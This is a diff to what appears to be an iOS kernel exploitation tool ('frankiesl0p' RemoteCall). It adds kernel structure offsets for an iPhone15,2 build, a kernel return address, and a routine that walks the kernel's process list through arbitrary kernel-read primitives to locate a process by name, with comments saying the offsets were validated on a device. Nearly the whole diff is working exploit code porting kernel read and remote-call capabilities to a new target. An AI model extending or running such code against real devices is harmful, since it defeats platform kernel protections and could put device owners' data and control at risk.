@@ -21,6 +21,12 @@
 #import <sys/sysctl.h>
 #import <sys/time.h>
 
+#import "rc_compat.h"
+
+// Route the RemoteCall core's NSLog lines into Documents/rc-self-test.log so
+// they are retrievable from the Files app (Terminus has no Xcode console).
+#define NSLog(...) RCLogLine([NSString stringWithFormat:__VA_ARGS__])
+
 #ifndef MPO_PROVISIONAL_ID_PROT_OPTOUT
 #define MPO_PROVISIONAL_ID_PROT_OPTOUT 0x8000
 #endif
@@ -207,6 +213,17 @@ int frankiesl0p_rc_exctest(void)
 
 #define RC_THREAD_MAX 64
 
+// Target-specific offsets needed before the main constant block.
+#if defined(RC_TARGET_24B119)
+#define RC_TARGET_THREAD_CHAIN     0x400
+#define RC_TARGET_THREAD_T_TRO     0x410
+#define RC_TARGET_THREAD_STATE_PTR 0x110
+#else
+#define RC_TARGET_THREAD_CHAIN     0x3f8
+#define RC_TARGET_THREAD_T_TRO     0x408
+#define RC_TARGET_THREAD_STATE_PTR 0x108
+#endif
+
 static int rc_task_thread_list(uint64_t task, uint64_t *out, int max)
 {
     uint64_t headAddr = task + 0x50;
@@ -214,11 +231,11 @@ static int rc_task_thread_list(uint64_t task, uint64_t *out, int max)
     int count = 0;
     for (int i = 0; i < max + 16 && cur && cur != headAddr; i++) {
         if ((cur >> 48) != 0xffff) break;
-        uint64_t tro = kread64(cur + 0x408);
+        uint64_t tro = kread64(cur + RC_TARGET_THREAD_T_TRO);
         if (tro && (kread64(tro) == cur)) {
             if (count < max) out[count++] = cur;
         }
-        cur = kread64(cur + 0x3f8);
+        cur = kread64(cur + RC_TARGET_THREAD_CHAIN);
     }
     return count;
 }
@@ -449,7 +466,7 @@ int frankiesl0p_rc_oracletest(void)
 // message, and catch the resulting fault on our exception port.
 // ---------------------------------------------------------------------------
 
-#define RC_OFF_THREAD_STATE_PTR 0x108   // struct thread -> arm_saved_state64
+#define RC_OFF_THREAD_STATE_PTR RC_TARGET_THREAD_STATE_PTR   // struct thread -> arm_saved_state64
 #define RC_OFF_STATE_PC         0x100
 #define RC_OFF_STATE_LR         0xf0
 #define RC_OFF_STATE_SP         0xf8
@@ -591,6 +608,37 @@ int frankiesl0p_rc_statetest(void)
 //     fault.  Finally the original state restores the thread.
 // ---------------------------------------------------------------------------
 
+#if defined(RC_TARGET_24B119)
+// iPhone15,2 / 24B119 (A16, xnu 13432.42.3~28).  Measured from the exact
+// kernelcache and validated read-only on device 2026-12-27.
+#define RC_TASK_THREADS         0x50
+#define RC_TASK_ITK_SPACE       0x310
+#define RC_TASK_EXC_GUARD       0x614
+#define RC_PROC_NAME            0x55c
+#define RC_THREAD_CHAIN         0x400
+#define RC_THREAD_T_TRO         0x410
+#define RC_THREAD_MUTEX_DATA    0x438   // mutex at 0x430, owner/data at +8
+#define RC_THREAD_CTID          0x4e8
+#define RC_TRO_PROC             0x18
+#define RC_TRO_TASK             0x28
+#define RC_TRO_EXC_ACTIONS      0x30
+#define RC_THREAD_SAVED_STATE   0x110
+#define RC_STATE_PC             0x100
+#define RC_STATE_LR             0xf0
+#define RC_STATE_SP             0xf8
+#define RC_STATE_FLAGS          0x10c
+#define RC_THREAD_AST           0x42c
+#define RC_CPU_DATA_P           0x1b8
+#define RC_CPU_ACTIVE_THREAD    0x30
+#define RC_CPU_PENDING_AST      0x4c
+#define RC_THREAD_EXC_OSREASON  0x3b0
+#define RC_THREAD_EXC_TYPE      0x3b4
+#define RC_THREAD_EXC_CODE      0x3b8
+#define RC_THREAD_EXC_SUBCODE   0x3c0
+#define RC_THREAD_MACHINE_FLAGS 0x100
+#define RC_THREAD_OPTIONS       0xc8
+#define RC_LR_AFTER_MTX_LOCK    0xfffffff00a1fa83cULL
+#else
 // Live-verified offsets (24B156, A13).
 #define RC_TASK_THREADS         0x50    // task.threads queue head (next at +0x50)
 #define RC_TASK_ITK_SPACE       0x310
@@ -616,6 +664,8 @@ int frankiesl0p_rc_statetest(void)
 #define RC_THREAD_EXC_TYPE      0x3ac
 #define RC_THREAD_EXC_CODE      0x3b0
 #define RC_THREAD_EXC_SUBCODE   0x3b8
+#define RC_LR_AFTER_MTX_LOCK    0xfffffff00a16538cULL
+#endif
 // 24B156 machine_thread starts at thread+0x100.  machine_thread_create
 // (static 0xa2df4b4 / 0xa2df4e4) zeroes arm_machine_flags and stores 1 when
 // task->disable_user_jop (task+0x358) is set, so in this build
@@ -849,6 +899,23 @@ static int rc_proc_comm_check(uint64_t proc, const char *name)
 static uint64_t rc_proc_by_name_once(const char *name)
 {
     uint64_t allproc = ksymbol(allproc);
+#if defined(RC_TARGET_24B119)
+    if (!allproc) {
+        /* 24B119: no static allproc.  Walk kernproc's le_prev chain backwards
+         * (validated prev->le_next == cur; head pointer is not a proc). */
+        uint64_t cur = rc_kernproc();
+        for (int i = 0; cur && i < 4096; i++) {
+            int match = rc_proc_comm_check(cur, name);
+            if (match == 1) return cur;
+            uint64_t prev = kread_ptr(cur + 8);
+            if (!rc_kptr_ok(prev) || kread64(prev) != cur) break;
+            uint32_t pid = kread32(prev + 0x60);
+            if (pid == 0 || pid > 200000) break;
+            cur = prev;
+        }
+        return 0;
+    }
+#endif
     if (!allproc) {
         NSLog(@"[rc] proc: allproc symbol missing");
         return 0;
@@ -958,7 +1025,9 @@ static uint64_t rc_stack_saved_state(uint64_t thread)
 // register slot in the context-saved state carries the callee's value, not
 // tro.  The frame is found by its saved return address; with
 // fp = sp+0x60 the spill sits at fp-0x48.
+#ifndef RC_LR_AFTER_MTX_LOCK
 #define RC_LR_AFTER_MTX_LOCK 0xfffffff00a16538cULL
+#endif
 #define RC_MTX_X27_SPILL_FROM_FP (-0x48)
 
 static uint64_t rc_find_spilled_tro(uint64_t kstack)
